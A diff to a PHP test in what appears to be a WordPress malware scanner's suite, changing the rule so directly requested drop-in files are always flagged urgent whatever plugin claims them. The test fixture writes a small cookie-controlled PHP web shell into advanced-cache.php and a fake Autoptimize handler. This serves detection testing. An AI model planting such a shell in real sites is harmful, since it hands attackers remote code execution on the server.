@@ -972,29 +972,35 @@ class Entries extends Test
 	}
 	
 	/**
-	 * RULE: a drop-in requested directly whose owner is installed is
-	 * executed_unverified INFO, learnt, its detail naming the owner — the
-	 * scan reads its code — while a drop-in name none of whose owners is
-	 * installed stays executed_content URGENT. Falsify: judge it as any file
-	 * loose in wp-content (W3 Total Cache's advanced-cache.php turns URGENT).
+	 * RULE: a drop-in requested directly is executed_content URGENT whether
+	 * or not a plugin that writes one by that name is installed: the name
+	 * and a directory under plugins say nothing of the code, and neither is
+	 * hard to make. Never learnt. Falsify: take the installed owner's word
+	 * (the shell under advanced-cache.php turns INFO and is learnt, and so
+	 * does the one beside an empty plugins/autoptimize/).
 	 */
-	public function aDropInItsOwnerWritesIsNoStranger(): bool
+	public function aDropInRequestedDirectlyIsUrgentWhoeverOwnsIt(): bool
 	{
+		$shell = "<?php\n\$a = \$_COOKIE;\nif(isset(\$a['k'])) { \$a['f'](\$a['x']); }\n";
 		$cache = $this->root . '/wp-content/advanced-cache.php';
-		$settings = $this->root . '/wp-content/wp-cache-config.php';
-		file_put_contents($cache, "<?php echo 1; // W3 Total Cache's page cache\n");
-		file_put_contents($settings, "<?php echo 1; // WP Super Cache's settings, the plugin not installed\n");
+		$handler = $this->root . '/wp-content/autoptimize_404_handler.php';
+		$made = $this->root . '/wp-content/plugins/autoptimize';
+		file_put_contents($cache, $shell);
+		file_put_contents($handler, $shell);
+		mkdir($made, 0700, true);
+		// W3 Total Cache is installed in the fixture tree; Autoptimize is an empty directory by its name
 		$owned = $this->judge('wp-content/advanced-cache.php', $this->record());
-		$orphan = $this->judge('wp-content/wp-cache-config.php', $this->record());
+		$claimed = $this->judge('wp-content/autoptimize_404_handler.php', $this->record());
 		unlink($cache);
-		unlink($settings);
+		unlink($handler);
+		rmdir($made);
 		
-		return ($owned['finding']['detector'] ?? '') === 'executed_unverified'
-			&& $owned['finding']['tier'] === 'info'
-			&& str_contains($owned['finding']['detail'], 'a drop-in owned by w3-total-cache, requested directly')
-			&& $owned['learn'] === true
-			&& ($orphan['finding']['detector'] ?? '') === 'executed_content'
-			&& $orphan['finding']['tier'] === 'urgent';
+		return ($owned['finding']['detector'] ?? '') === 'executed_content'
+			&& $owned['finding']['tier'] === 'urgent'
+			&& $owned['learn'] === false
+			&& ($claimed['finding']['detector'] ?? '') === 'executed_content'
+			&& $claimed['finding']['tier'] === 'urgent'
+			&& $claimed['learn'] === false;
 	}
 	
 	public function judgePluginsAgainstTheirLists(): bool
